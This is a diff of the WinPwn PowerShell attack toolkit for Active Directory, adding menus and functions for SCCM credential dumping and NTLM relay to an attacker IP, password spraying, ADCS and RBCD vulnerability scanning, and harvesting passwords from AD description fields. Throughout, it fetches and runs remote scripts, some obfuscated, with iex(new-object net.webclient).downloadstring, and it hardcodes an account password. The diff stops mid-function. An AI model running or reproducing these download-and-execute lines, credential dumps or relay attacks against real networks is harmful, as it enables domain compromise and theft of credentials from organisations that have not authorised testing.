+        Write-Host -ForegroundColor Green '27. Enumerate ADCS Template informations and permissions via Certify!'
+        Write-Host -ForegroundColor Green '28. Check LDAP/LDAPS Signing and or Channel Binding'
+        Write-Host -ForegroundColor Green '29. (Ab)use some SCCM stuff'
+	Write-Host -ForegroundColor Green '30. Spray pre2k passwords'
+    Write-Host -ForegroundColor Green '31. Use ShadowHound (ADModule - ADWS) to collect BH data'
+    Write-Host -ForegroundColor Green '32. Use ShadowHound (LDAP search) to collect BH data'
+        Write-Host -ForegroundColor Green '33. Go back '
         Write-Host "================ WinPwn ================"
         $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
 
@@ -1895,29 +2277,309 @@ __        ___       ____
         {
              1{generaldomaininfo}
              2{reconAD}
-             3{Sharphound}
-             4{Find-InterestingDomainShareFile >> "$currentPath\DomainRecon\InterestingDomainshares.txt"}
+             3{SharpHoundMenu}
+             4{IEX($viewdevobfs)
+             Find-InterestingDomainShareFile >> "$currentPath\DomainRecon\InterestingDomainshares.txt"}
              5{shareenumeration}
-             6{invoke-expression 'cmd /c start powershell -Command {$Wcl = new-object System.Net.WebClient;$Wcl.Proxy.Credentials = [System.Net.CredentialCache]::DefaultNetworkCredentials;IEX(New-Object Net.WebClient).DownloadString(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/ACLight/master/ACLight2/ACLight2.ps1'');Start-ACLsAnalysis;Write-Host -ForegroundColor Yellow ''Moving Files:'';mv C:\Results\ .\DomainRecon\;}'}
+             6{invoke-expression 'cmd /c start powershell -Command {$Wcl = new-object System.Net.WebClient;$Wcl.Proxy.Credentials = [System.Net.CredentialCache]::DefaultNetworkCredentials;IEX(New-Object Net.WebClient).DownloadString(''$S3cur3Th1sSh1t_repo/ACLight/master/ACLight2/ACLight2.ps1'');Start-ACLsAnalysis;Write-Host -ForegroundColor Yellow ''Moving Files:'';mv C:\Results\ .\DomainRecon\;}'}
              7{spoolvulnscan}
              8{powerSQL}
              9{MS17-10}
              10{domainshares}
              11{GPOAudit}
-             12{bluekeep}
-             13{fruit}
-             14{groupsearch}
-             15{latmov}
-	     16{printercheck}
-	     17{RBCD-Check}
-	     18{GPORemoteAccessPolicy}
-         19{zerologon}
-	 20{Domainpassspray -emptypasswords}
-	 21{Domainpassspray -usernameaspassword}
-         22{Oxidresolver}
+             12{Grouper3}
+             13{bluekeep}
+             14{fruit}
+             15{groupsearch}
+             16{latmov}
+       17{printercheck}
+       18{RBCD-Check}
+       19{GPORemoteAccessPolicy}
+         20{zerologon}
+      21{Domainpassspray -emptypasswords}
+      22{Domainpassspray -usernameaspassword}
+         23{Oxidresolver}
+         24{ADCSInfos}
+         25{Invoke-RBDC-over-DAVRPC}
+         26{Invoke-VulnerableADCSTemplates}
+         27{Invoke-ADCSTemplateRecon}
+         28{LDAPChecksMenu}
+         29{SCCMMenu}
+	 30{Domainpassspray -pre2k}
+     31{shadowHound -adm}
+     32{shadowhound}
        }
     }
- While ($masterquestion -ne 23)
+  While ($masterquestion -ne 33)
+}
+
+function shadowHound
+{
+
+[CmdletBinding()]
+    Param (
+    [Switch]
+        $adm
+)
+
+if ($adm)
+{
+    iex ($admodule)  
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/ShadowHound-Adm.ps1')
+
+     ShadowHound-ADM -OutputFilePath "$currentPath\DomainRecon\ldap_output_adws.txt" -SplitSearch -LetterSplitSearch
+
+
+     Write-Host "Data collected, now you need to parse them with BofHound or split.py"
+     Write-Host ""
+     Write-Host "python3 bofhound.py -i ldap_output_adws.txt -p All --parser ldapsearch"
+     Write-Host ""
+     Write-Host "Depending on the file size (>100MB), you may want to split the output JSON file using tools like ShredHound"
+
+}
+else
+{
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/ShadowHound-DS.ps1')
+    ShadowHound-DS -OutputFile "$currentPath\DomainRecon\ldap_output.txt"
+
+     Write-Host "Data collected, now you need to parse them with BofHound or split.py"
+     Write-Host ""
+     Write-Host "python3 bofhound.py -i ldap_output.txt -p All --parser ldapsearch"
+     Write-Host ""
+     Write-Host "Depending on the file size (>100MB), you may want to split the output JSON file using tools like ShredHound"
+}
+
+
+
+
+}
+
+function SCCMMenu
+{
+        do
+        {
+       @'
+             
+__        ___       ____                 
+\ \      / (_)_ __ |  _ \__      ___ __  
+ \ \ /\ / /| | '_ \| |_) \ \ /\ / | '_ \ 
+  \ V  V / | | | | |  __/ \ V  V /| | | |
+   \_/\_/  |_|_| |_|_|     \_/\_/ |_| |_|
+   --> SCCM Actions
+'@
+            Write-Host "================ WinPwn ================"
+            Write-Host -ForegroundColor Green "1. Locate the SCCM Server if used! "
+            Write-Host -ForegroundColor Green "2. Relay authentication from the SCCM server to your attacker system for Lateral Movement! "
+            Write-Host -ForegroundColor Green "3. Get NAA Credentials via @xpn technique (https://blog.xpnsec.com/unobfuscating-network-access-accounts/)! "
+            Write-Host -ForegroundColor Green "4. Dump and decrypt Network Access Account (NAA) credentials from the local SCCM client machine - needs local Admin (https://posts.specterops.io/the-phantom-credentials-of-sccm-why-the-naa-wont-die-332ac7aa1ab9)! "
+            Write-Host -ForegroundColor Green '5. Go back '
+            Write-Host "================ WinPwn ================"
+            $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
+            
+            Switch ($masterquestion) 
+            {
+                1{SCCMLocate}
+                2{SCCMForceAuth}
+                3{SCCMXPN}
+                4{SCCMDumpNAA}
+             }
+        }
+        While ($masterquestion -ne 5)
+
+}
+
+function SCCMLocate
+{
+
+    Param
+    (   
+        [Switch]
+        $consoleoutput
+    )
+    if(!$consoleoutput){pathcheck}
+
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-MalSCCM.ps1')
+    if(!$consoleoutput){$out = Invoke-MalSCCM locate; $out; $out >> "$currentPath\DomainRecon\SCCMServer.txt"}else{Invoke-MalSCCM locate}
+
+}
+
+function SCCMXPN
+{
+
+    Param
+    (   
+        [Switch]
+        $consoleoutput
+    )
+    if(!$consoleoutput){pathcheck}
+
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpSCCM.ps1')
+    if(!$consoleoutput){$out = Invoke-SharpSCCM -command "get naa -u WinPwn$ -p Aut0mat3S0mePentestT4sks!"; $out; $out >> "$currentPath\Exploitation\SCCMXpnCreds.txt"}else{Invoke-SharpSCCM -command "get naa -u WinPwn$ -p Aut0mat3S0mePentestT4sks!"}
+    Write-Host "Dont forget to cleanup and REMOVE the WinPwn$ Computer Account!!!!!!!!!"
+}
+
+function SCCMDumpNAA
+{
+
+    Param
+    (   
+        [Switch]
+        $consoleoutput
+    )
+    if(!$consoleoutput){pathcheck}
+    if (isadmin)
+    {
+        iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpSCCM.ps1')
+        if(!$consoleoutput){$out = Invoke-SharpSCCM -command "local naa wmi"; $out; $out >> "$currentPath\Exploitation\SCCM_naa_Creds.txt"}else{Invoke-SharpSCCM -command "local naa wmi"}
+    }
+    else
+    {
+        Write-Host "No elevated prompt, you need local Admin Privs!"
+    }
+}
+
+function SCCMForceAuth
+{
+    Param
+    (   
+        [Switch]
+        $consoleoutput
+    )
+    if(!$consoleoutput){pathcheck}
+    $serverName = Read-Host -Prompt "Please enter the SCCM Server Hostname/IP: "
+    $siteCode = Read-Host -Prompt "Please enter the SCCM Server Sitecode: "
+    $relayIP = Read-Host -Prompt "Please enter your attacker IP (e.G. where Responder/Ntlmrelayx.py is running): "
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpSCCM.ps1')
+    if(!$consoleoutput){$out = Invoke-SharpSCCM -command "$serverName $siteCode invoke client-push -t $relayIP"; $out >> "$currentPath\Exploitation\SCCMXpnCreds.txt"}else{Invoke-SharpSCCM -command "$serverName $siteCode invoke client-push -t $relayIP"}
+
+}
+
+
+function LDAPChecksMenu
+{
+        do
+        {
+       @'
+             
+__        ___       ____                 
+\ \      / (_)_ __ |  _ \__      ___ __  
+ \ \ /\ / /| | '_ \| |_) \ \ /\ / | '_ \ 
+  \ V  V / | | | | |  __/ \ V  V /| | | |
+   \_/\_/  |_|_| |_|_|     \_/\_/ |_| |_|
+   --> LDAP Checks
+'@
+            Write-Host "================ WinPwn ================"
+            Write-Host -ForegroundColor Green "1. @klezVirus's SharpLdapRelayScan (requires username/password)! "
+            Write-Host -ForegroundColor Green "2. @cube0x0's LdapSignCheck ! "
+            Write-Host -ForegroundColor Green '3. Go back '
+            Write-Host "================ WinPwn ================"
+            $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
+            
+            Switch ($masterquestion) 
+            {
+                1{SharpLdapRelayScan}
+                2{LdapSignCheck}
+             }
+        }
+        While ($masterquestion -ne 3)
+
+
+}
+
+function SharpLdapRelayScan
+{
+# Credit to https://github.com/klezVirus/SharpLdapRelayScan
+
+    Param
+    (   
+        [Switch]
+        $consoleoutput,
+        [String]
+        $username,
+        [String]
+        $password
+    )
+    if(!$consoleoutput){pathcheck}
+
+    if([string]::IsNullOrEmpty($username))
+    {
+        $username = Read-Host -Prompt 'Please enter a valid username:'
+    }
+    if([string]::IsNullOrEmpty($password))
+    {
+        $password = Read-Host -Prompt 'Please enter a valid password:'
+    }
+
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpLdapRelayScan.ps1')
+    if(!$consoleoutput){Invoke-SharpLdapRelayScan -Command "-u $username -p $password" >> "$currentPath\DomainRecon\LDAPSigningInfos.txt"}else{Invoke-SharpLdapRelayScan -Command "-u $username -p $password"}
+
+
+}
+
+function LdapSignCheck
+{
+
+# Credit to https://github.com/cube0x0/LdapSignCheck
+
+    Param
+    (   
+        [Switch]
+        $consoleoutput
+    )
+    if(!$consoleoutput){pathcheck}
+
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-LdapSignCheck.ps1')
+    if(!$consoleoutput){Invoke-LdapSignCheck -command "" >> "$currentPath\DomainRecon\LDAPSigningInfos.txt"}else{Invoke-LdapSignCheck -command ""}
+
+}
+
+function Invoke-ADCSTemplateRecon
+{
+    Param
+    (   
+        [Switch]
+        $consoleoutput
+    )
+    if(!$consoleoutput){pathcheck}
+
+    $currentPath = (Get-Item -Path ".\" -Verbose).FullName
+    IEX($Certify)
+
+    Write-Host -ForegroundColor Yellow "Collecting general CA/ADCS informations!"
+    if(!$consoleoutput){Invoke-Certify cas >> "$currentPath\DomainRecon\ADCS_Infos.txt"}else{Invoke-Certify cas}
+
+    Write-Host -ForegroundColor Yellow "Checking enrolleeSuppliesSubject templates!"
+    if(!$consoleoutput){Invoke-Certify find /enrolleeSuppliesSubject >> "$currentPath\DomainRecon\ADCS_enrolleeSuppliesSubject.txt"}else{Invoke-Certify find /enrolleeSuppliesSubject}
+
+    Write-Host -ForegroundColor Yellow "Checking templates with Client authentication enabled!"
+    if(!$consoleoutput){Invoke-Certify find /clientauth >> "$currentPath\DomainRecon\ADCS_ClientAuthTemplates.txt"}else{Invoke-Certify find /clientauth}
+
+    Write-Host -ForegroundColor Yellow "Checking all templates permissions!"
+    if(!$consoleoutput){Invoke-Certify find /showAllPermissions >> "$currentPath\DomainRecon\ADCS_Template_AllPermissions.txt"}else{Invoke-Certify find /showAllPermissions}
+
+    Write-Host -ForegroundColor Yellow "Enumerate access control information for PKI objects!"
+    if(!$consoleoutput){Invoke-Certify pkiobjects >> "$currentPath\DomainRecon\ADCS_Template_AllPermissions.txt"}else{Invoke-Certify pkiobjects}
+
+
+    Write-Host -ForegroundColor Yellow "You should check the privileges/groups for enrollment and or for modification rights!"
+
+}
+
+function Invoke-VulnerableADCSTemplates
+{
+
+    Param
+    (   
+        [Switch]
+        $consoleoutput
+    )
+    if(!$consoleoutput){pathcheck}
+
+    $currentPath = (Get-Item -Path ".\" -Verbose).FullName
+
+    IEX($Certify)
+    if(!$consoleoutput){Invoke-Certify find /vulnerable >> "$currentPath\Vulnerabilities\ADCSVulnerableTemplates.txt"}else{Invoke-Certify find /vulnerable}
+
 }
 
 function generaldomaininfo{
@@ -1931,22 +2593,30 @@ function generaldomaininfo{
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/DomainPasswordSpray.ps1')
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/view.ps1')
+     #Search for AD-Passwords in description fields
+    Write-Host -ForegroundColor Yellow '------->  Searching for passwords in active directory description fields..'
+    
+    iex ($admodule)            
+    
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/adpass.ps1')
+
+    if(!$consoleoutput){thyme >> "$currentPath\DomainRecon\Passwords_in_description.txt"}else{Write-Host -ForegroundColor Yellow '------->  Passwords in description fields:';thyme}
+
+    
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/view.ps1')
     $domain_Name = skulked
     $Domain = $domain_Name.Name
 
     Write-Host -ForegroundColor Yellow '-------> Starting Domain Recon phase:'
 
     Write-Host -ForegroundColor Yellow 'Creating Domain User-List:'
-    Get-DomainUserList -Domain $domain_Name.Name -RemoveDisabled -RemovePotentialLockouts | Out-File -Encoding ascii "$currentPath\DomainRecon\userlist.txt"
     
     Write-Host -ForegroundColor Yellow 'Searching for Exploitable Systems:'
     if(!$consoleoutput){inset >> "$currentPath\DomainRecon\ExploitableSystems.txt"}else{inset}
 
     #P0werview functions, string replaced version
     Write-Host -ForegroundColor Yellow '------->  All those PowerView Network Skripts for later Lookup getting executed and saved:'
-if(!$consoleoutput){	
+  if(!$consoleoutput){	
     try{
             skulked >> "$currentPath\DomainRecon\NetDomain.txt"
             televisions >> "$currentPath\DomainRecon\NetForest.txt"
@@ -1954,7 +2624,7 @@ if(!$consoleoutput){
             odometer >> "$currentPath\DomainRecon\NetDomainController.txt"  
             Houyhnhnm >> "$currentPath\DomainRecon\NetUser.txt"    
             Randal >> "$currentPath\DomainRecon\NetSystems.txt"
-	        Get-Printer >> "$currentPath\DomainRecon\localPrinter.txt"
+          Get-Printer >> "$currentPath\DomainRecon\localPrinter.txt"
             damsels >> "$currentPath\DomainRecon\NetOU.txt"    
             xylophone >> "$currentPath\DomainRecon\NetSite.txt"  
             ignominies >> "$currentPath\DomainRecon\NetSubnet.txt"
@@ -1986,7 +2656,7 @@ if(!$consoleoutput){
             Write-Host -ForegroundColor Yellow '------->  NetSystems'
             Randal 
             Write-Host -ForegroundColor Yellow '------->  LocalPrinter'
-	        Get-Printer
+          Get-Printer
             Write-Host -ForegroundColor Yellow '------->  NetOU'
             damsels
             Write-Host -ForegroundColor Yellow '------->  NetSite'     
@@ -2015,41 +2685,139 @@ if(!$consoleoutput){
             condor 
         }catch{Write-Host "Got an error"}
         }
-	IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewdevobfs.ps1')
+  IEX ($viewdevobfs)
     if(!$consoleoutput){breviaries -Printers >> "$currentPath\DomainRecon\DomainPrinters.txt"}else{Write-Host -ForegroundColor Yellow "------->  DomainPrinters";breviaries -Printers} 	        
-	IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/SPN-Scan.ps1')
-	if(!$consoleoutput){Discover-PSInterestingServices >> "$currentPath\DomainRecon\SPNScan_InterestingServices.txt"}else{Write-Host -ForegroundColor Yellow "------->  InterestingSPNs";Discover-PSInterestingServices}
-    
+  IEX(New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/SPN-Scan.ps1')
+  if(!$consoleoutput){Discover-PSInterestingServices >> "$currentPath\DomainRecon\SPNScan_InterestingServices.txt"}else{Write-Host -ForegroundColor Yellow "------->  InterestingSPNs";Discover-PSInterestingServices}
+  
+
+  # Simple Script to check if RBCD could potentially be abused.
+# For that we check the ms-DS-MachineAccountQuota value which determines how many computer objects can be added.
+# We also check who can add computer accounts to the domain by querying the Default Domain Controllers Policy for the SeMachineAccountPrivilege attribute.
+# This is not failsafe, especially the latter part.
+# If run from a non domain joined system run it using runas:
+# runas /netonly /user:DOMAIN.FQDN\USER.NAME powershell
+
+# Proudly brought to you by @LuemmelSec
+
+# If in Domain context we can also just use AD PS cmdlets to query for the quota:
+# Get-ADDomain | Select-Object -ExpandProperty DistinguishedName | Get-ADObject -Properties 'ms-DS-MachineAccountQuota'
+
+$mySearcher = New-Object System.DirectoryServices.DirectorySearcher
+$objDomain = New-Object System.DirectoryServices.DirectoryEntry
+ 
+# it is possible to specify manually a ldap search Path and provide credentials instead:
+#$mySearcher.SearchRoot = "LDAP://DC=DOMAIN,DC=LOCAL",USERNAME,PASSWORD)
+ 
+$mySearcher.SearchRoot = $objDomain
+ 
+# search for object class "domain"
+$mySearcher.Filter = "(& (objectClass=domain))"
+$mySearcher.SearchScope = "sub"
+ 
+# specifiy the attributes you would like to retrieve
+$myAttributes = ("name", "ms-DS-MachineAccountQuota")
+$mySearcher.PropertiesToLoad.AddRange($myAttributes)
+ 
+$searchresult = $mySearcher.FindAll()
+foreach ($i in $searchresult.Properties.PropertyNames){
+    if($i -eq "ms-ds-machineaccountquota"){
+    $MAQ= $searchresult.Properties.$i
+    }
+}
+
+[xml]$GPOXML= Get-GPOReport -Name "Default Domain Controllers Policy" -ReportType Xml
+foreach ($p in $GpoXml.GPO.Computer.ExtensionData.Extension.UserRightsAssignment) {
+    if($p.name -eq "SeMachineAccountPrivilege"){
+    $SeMachineAccountPrivilege = $p.InnerText
+    }
+}
+
+if(($MAQ -gt 0) -and ($SeMachineAccountPrivilege -match "Authenti")){
+    if($consoleoutput){
+        Write-Host "### RBCD abusable ### " -ForegroundColor Green
+        Write-Host "Users / Groups: $($SeMachineAccountPrivilege -Split("SeMachineAccountPrivilege"))"
+        Write-Host "Quota: $($MAQ)"
+        }
+        else
+        {Write-Host "### RBCD abusable ###, Computer Account Creation is allowed for Authenticated Users " >> "$currentPath\Vulnerabilities\RBCD_Possible.txt"}
+    }
+
+if(($MAQ -lt 1) -or ($SeMachineAccountPrivilege -notmatch "Authenti")){
+    if($consoleoutput){
+        Write-Host "### RBCD NOT abusable ### " -ForegroundColor Red
+        Write-Host "Users / Groups: $($SeMachineAccountPrivilege -Split("SeMachineAccountPrivilege"))"
+        Write-Host "Quota: $($MAQ)"
+        }
+        else{}
+    }
 	    
-    #Search for AD-Passwords in description fields
-    Write-Host -ForegroundColor Yellow '------->  Searching for passwords in active directory description fields..'
-    
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/ADModuleImport.ps1')            
-    
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/adpass.ps1')
-
-    if(!$consoleoutput){thyme >> "$currentPath\DomainRecon\Passwords_in_description.txt"}else{Write-Host -ForegroundColor Yellow '------->  Passwords in description fields:';thyme}
-
     if(!$consoleoutput){Get-ADUser -Filter {UserAccountControl -band 0x0020} >> "$currentPath\Vulnerabilities\UsersWithoutPasswordPolicy.txt"}else{Write-Host -ForegroundColor Yellow '------->  Users without password policy:';Get-ADUser -Filter {UserAccountControl -band 0x0020}}
 
+    if(!$consoleoutput)
+    {
+      Get-ADComputer -LDAPFilter "(&(userAccountControl=4128)(logonCount=0))" >> "$currentPath\Vulnerabilities\Pre2000Computers.txt"
+    }
+    else
+    {
+      Write-Host -ForegroundColor Yellow '------->  Potentially Pre-Created Computer Accounts with password equal to hostname in lowercase :'
+      Get-ADComputer -LDAPFilter "(&(userAccountControl=4128)(logonCount=0))"
+    }
+
+# Dictionary to hold superclass names
+$superClass = @{}
+
+# List to hold class names that inherit from container and are allowed to live under computer object
+$vulnerableSchemas = [System.Collections.Generic.List[string]]::new()
+
+# Resolve schema naming context
+$schemaNC = (Get-ADRootDSE).schemaNamingContext
+
+# Enumerate all class schemas
+$classSchemas = Get-ADObject -LDAPFilter '(objectClass=classSchema)' -SearchBase $schemaNC -Properties lDAPDisplayName,subClassOf,possSuperiors
+
+# Enumerate all class schemas that computer is allowed to contain
+$computerInferiors = $classSchemas |Where-Object possSuperiors -eq 'computer'
+
+# Populate superclass table
+$classSchemas |ForEach-Object {
+    $superClass[$_.lDAPDisplayName] = $_.subClassOf
+}
+
+# Resolve class inheritance for computer inferiors
+$computerInferiors |ForEach-Object {
+  $class = $cursor = $_.lDAPDisplayName
+  while($superClass[$cursor] -notin 'top'){
+    if($superClass[$cursor] -eq 'container'){
+      $vulnerableSchemas.Add($class)
+      break
+    }
+    $cursor = $superClass[$cursor]
+  }
+}
+
+# Outpupt list of vulnerable class schemas 
+$vulnerableSchemas
+if(!$consoleoutput){$vulnerableSchemas >> "$currentPath\Vulnerabilities\VulnerableSchemas.txt"}else{Write-Host -ForegroundColor Yellow '------->  Found vulnerable old Exchange Schema (https://twitter.com/tiraniddo/status/1420754900984631308):';$vulnerableSchemas}
+
     Write-Host -ForegroundColor Yellow '-------> Searching for Users without password Change for a long time'
-	$Date = (Get-Date).AddYears(-1).ToFileTime()
+  $Date = (Get-Date).AddYears(-1).ToFileTime()
     if(!$consoleoutput){prostituted -LDAPFilter "(pwdlastset<=$Date)" -Properties samaccountname,pwdlastset >> "$currentPath\DomainRecon\Users_Nochangedpassword.txt"}else{prostituted -LDAPFilter "(pwdlastset<=$Date)" -Properties samaccountname,pwdlastset}
 	
     if(!$consoleoutput){
-	    prostituted -LDAPFilter "(!userAccountControl:1.2.840.113556.1.4.803:=2)" -Properties distinguishedname >> "$currentPath\DomainRecon\Enabled_Users1.txt"
+      prostituted -LDAPFilter "(!userAccountControl:1.2.840.113556.1.4.803:=2)" -Properties distinguishedname >> "$currentPath\DomainRecon\Enabled_Users1.txt"
         prostituted -UACFilter NOT_ACCOUNTDISABLE -Properties distinguishedname >> "$currentPath\DomainRecon\Enabled_Users2.txt"
-	}
+  }
     else
     {
         Write-Host -ForegroundColor Yellow '-------> Enabled Users'
         prostituted -UACFilter NOT_ACCOUNTDISABLE -Properties distinguishedname
     }
     Write-Host -ForegroundColor Yellow '-------> Searching for Unconstrained delegation Systems and Users'
-	if(!$consoleoutput){
+  if(!$consoleoutput){
     $Computers = breviaries -Unconstrained -Properties DnsHostName >> "$currentPath\DomainRecon\Unconstrained_Delegation_Systems.txt"
     $Users = prostituted -AllowDelegation -AdminCount >> "$currentPath\DomainRecon\AllowDelegationUsers.txt"
-	$Users.samaccountname >> "$currentPath\DomainRecon\AllowDelegationUsers_samaccountnames_only.txt"     
+    $Users.samaccountname >> "$currentPath\DomainRecon\AllowDelegationUsers_samaccountnames_only.txt"     
     }
     else
     {
@@ -2060,21 +2828,207 @@ if(!$consoleoutput){
         $Users.samaccountname
     }
     Write-Host -ForegroundColor Yellow '-------> Identify kerberos and password policy..'
-	$DomainPolicy = forsakes -Policy Domain
+  $DomainPolicy = forsakes -Policy Domain
     if(!$consoleoutput){
     $DomainPolicy.KerberosPolicy >> "$currentPath\DomainRecon\Kerberospolicy.txt"
     $DomainPolicy.SystemAccess >> "$currentPath\DomainRecon\Passwordpolicy.txt"
-	}
+  }
     else
     {
         $DomainPolicy.KerberosPolicy
         $DomainPolicy.SystemAccess
     }
-	Write-Host -ForegroundColor Yellow '-------> Searching for LAPS Administrators'
+  Write-Host -ForegroundColor Yellow '-------> Searching for LAPS Administrators'
     if(!$consoleoutput){lapschecks}else{lapschecks -noninteractive -consoleoutput}
 	
     Write-Host -ForegroundColor Yellow '-------> Searching for Systems we have RDP access to..'
-	if(!$consoleoutput){rewires -LocalGroup RDP -Identity $env:Username -domain $domain  >> "$currentPath\DomainRecon\RDPAccess_Systems.txt"}else{rewires -LocalGroup RDP -Identity $env:Username -domain $domain} 
+  if(!$consoleoutput){rewires -LocalGroup RDP -Identity $env:Username -domain $domain  >> "$currentPath\DomainRecon\RDPAccess_Systems.txt"}else{rewires -LocalGroup RDP -Identity $env:Username -domain $domain} 
+}
+
+function Invoke-RBDC-over-DAVRPC
+{
+  <#
+        .DESCRIPTION
+        Search in AD for pingable Windows servers and Check if they are vulnerable to RBCD via Petitpotam + relay to ldap.
+        https://gist.github.com/gladiatx0r/1ffe59031d42c08603a3bde0ff678feb
+        Author: @S3cur3Th1sSh1t
+        License: BSD 3-Clause
+    #>
+    #Domain Recon
+    [CmdletBinding()]
+    Param (
+        [Switch]
+        $noninteractive,
+        [Switch]
+        $consoleoutput   
+    )
+    if(!$consoleoutput){pathcheck}
+    $currentPath = (Get-Item -Path ".\" -Verbose).FullName
+
+    IEX ($viewdevobfs)
+    $serversystems = "yes"
+    if(!$noninteractive)
+    {
+        $serversystems = Read-Host -Prompt 'Start DAV RPC Scan for Windows Servers only (alternatively we can scan all Servers + Clients but this can take a while)? (yes/no)'
+    }
+    if ($serversystems -eq "yes" -or $serversystems -eq "y" -or $serversystems -eq "Yes" -or $serversystems -eq "Y")
+    {
+      if(Test-Path -Path "$currentPath\DomainRecon\Windows_Servers.txt")
+        {
+            Write-Host -ForegroundColor Yellow "Found an existing Server list, using this one instead of generating a new one!"
+            $ActiveServers = Get-Content "$currentPath\DomainRecon\Windows_Servers.txt"
+        }
+        else
+        {
+            Write-Host -ForegroundColor Yellow 'Searching for active Servers in the domain, this can take a while depending on the domain size'
+          $ActiveServers = breviaries -Ping -OperatingSystem "Windows Server*"
+            $ActiveServers = $ActiveServers.dnshostname
+            if(!$consoleoutput){$ActiveServers >> "$currentPath\DomainRecon\Windows_Servers.txt"}
+        }
+    foreach ($acserver in $ActiveServers)
+        {
+      try{
+             $path = ""
+             $path = Get-ChildItem -Path "\\$acserver\pipe\DAV RPC SERVICE"
+               if (!($path -eq $null))
+               {
+                 Write-Host -ForegroundColor Yellow "Found vulnerable Server - " + $acserver + ". If no LDAP Signing is enforced (default config) you can pwn via https://gist.github.com/gladiatx0r/1ffe59031d42c08603a3bde0ff678feb!"
+                 if(!$consoleoutput){echo "$acserver" >> "$currentPath\Vulnerabilities\RBCD_Petitpotam_VulnerableServers.txt"}else{Write-Host -ForegroundColor Red $acserver + "is vulnerable to RBCD via Petitpotam LDAP relay!"}
+               }
+      }catch{}
+        }
+    }
+    else
+    {
+        if(Test-Path -Path "$currentPath\DomainRecon\Windows_Systems.txt")
+        {
+            Write-Host -ForegroundColor Yellow "Found an existing Windows system list, using this one instead of generating a new one!"
+            $ActiveServers = Get-Content "$currentPath\DomainRecon\Windows_Systems.txt"
+        }
+        else
+        {
+            Write-Host -ForegroundColor Yellow 'Searching every windows system in the domain, this can take a while depending on the domain size'
+          $ActiveServers = breviaries -Ping -OperatingSystem "Windows*"
+            $ActiveServers = $ActiveServers.dnshostname
+            if(!$consoleoutput){$ActiveServers >> "$currentPath\DomainRecon\Windows_Systems.txt"}
+        }
+    foreach ($acserver in $ActiveServers)
+        {
+      try{
+             $path = ""
+             $path = Get-ChildItem -Path "\\$acserver\pipe\DAV RPC SERVICE"
+               if (!($path -eq $null))
+               {
+                    Write-Host -ForegroundColor Yellow "Found vulnerable System - " + $acserver + ". If no LDAP Signing is enforced (default config) you can pwn via https://gist.github.com/gladiatx0r/1ffe59031d42c08603a3bde0ff678feb!"
+                    if(!$consoleoutput){echo "$acserver" >> "$currentPath\Vulnerabilities\RBCD_Petitpotam_VulnerableSystems.txt"}else{Write-Host -ForegroundColor Red $acserver + "is vulnerable to RBCD via Petitpotam LDAP relay!"}
+               }
+      }catch{}
+        }
+    }
+
+}
+
+function ADCSInfos
+{
+    Param
+    (   
+        [Switch]
+        $consoleoutput
+    )
+    if(!$consoleoutput){pathcheck}
+    $currentPath = (Get-Item -Path ".\" -Verbose).FullName
+
+    iex($admodule)
+    $Dom = Get-ADDomain
+    Write-Host -ForegroundColor Yellow '-------> Searching AD for ADCS Servers'
+    $ServerSearch = "CN=AIA,CN=Public Key Services,CN=Services,CN=Configuration,$Dom"
+    $Servers = Get-ADObject -Filter 'ObjectClass -eq "certificationAuthority"' -SearchBase $ServerSearch
+    if($consoleoutput){$Servers}else{$Servers >> "$currentPath\DomainRecon\ADCSServer.txt"}
+
+    $SearchCertTemplates = "CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,$Dom"
+    Write-Host -ForegroundColor Yellow '-------> Searching AD for ADCS Templates'
+    $CertTemplates = Get-ADObject -Filter 'ObjectClass -eq "pKICertificateTemplate"' -SearchBase $SearchCertTemplates
+    if($consoleoutput){$CertTemplates}else{$CertTemplates >> "$currentPath\DomainRecon\ADCSTemplates.txt"}
+
+    Write-Host -ForegroundColor Yellow '-------> Searching for the active CA-Server and checking for ESC8 (https://posts.specterops.io/certified-pre-owned-d95910965cd2)'
+    foreach ($Server in $servers.name)
+    {
+        $Domain = [System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain().Name
+        $FQDN = $Server + "." + $Domain
+        try
+        {
+            $Resolve = Resolve-DNSNAme $FQDN
+            $IP = $Resolve.IPAddress
+            Write-Host -ForegroundColor Yellow "$FQDN resolves to $IP"
+            
